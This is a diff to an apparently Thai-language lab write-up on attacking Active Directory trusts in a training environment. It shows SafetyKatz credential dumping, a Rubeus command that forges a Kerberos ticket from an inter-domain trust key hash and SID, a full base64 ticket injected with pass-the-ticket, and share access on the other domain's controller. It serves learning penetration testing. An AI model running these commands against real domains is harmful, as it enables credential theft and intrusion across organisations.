@@ -100,22 +100,29 @@ SafetyKatz.exe -Command '"lsadump::lsa /patch"'
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args evasive-silver /service:krbtgt/DOLLARCORP.MONEYCORP.LOCAL /rc4:9d8dc96c878b7168cbc1e1c505cb6bde /sid:S-1-5-21-719815819-3726368948-3917688648 /ldap /user:Administrator /nowrap
 ```
 
+```powershell
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgs /service:cifs/eurocorp-dc.eurocorp.LOCAL /dc:eurocorp-dc.eurocorp.LOCAL /ptt /ticket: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
+```
+
+```powershell
+dir \\eurocorp-dc.eurocorp.local\SharedwithDCorp\
+```
+
 ค่าสำคัญครับ
 
 ```
 /rc4  → NTLM Hash ของ External Trust Key
 /sid  → SID ของ dollarcorp
-/sids → SID ของ eurocorp ที่ Trust อนุญาต
 ```
 
 → ได้ **Forged Ticket** เป็น Base64 มาครับ
 
-|Entry|ใช้เมื่อไหร่|
-|---|---|
-|**[In] dollarcorp→eurocorp**|✅ ปลอมตั๋วไปโจมตี eurocorp (Obj.20)|
-|[Out] eurocorp→dollarcorp|ถ้า eurocorp โจมตี dollarcorp กลับ|
-|[In-1]|key เก่า ไม่ใช้แล้ว|
-|[In] dollarcorp→moneycorp|ใช้สำหรับ Obj.18 (child→parent) คนละ objective|
+| Entry                        | ใช้เมื่อไหร่                                   |
+| ---------------------------- | ---------------------------------------------- |
+| **[In] dollarcorp→eurocorp** | ✅ ปลอมตั๋วไปโจมตี eurocorp (Obj.20)            |
+| [Out] eurocorp→dollarcorp    | ถ้า eurocorp โจมตี dollarcorp กลับ             |
+| [In-1]                       | key เก่า ไม่ใช้แล้ว                            |
+| [In] dollarcorp→moneycorp    | ใช้สำหรับ Obj.18 (child→parent) คนละ objective |
 
 ---
 
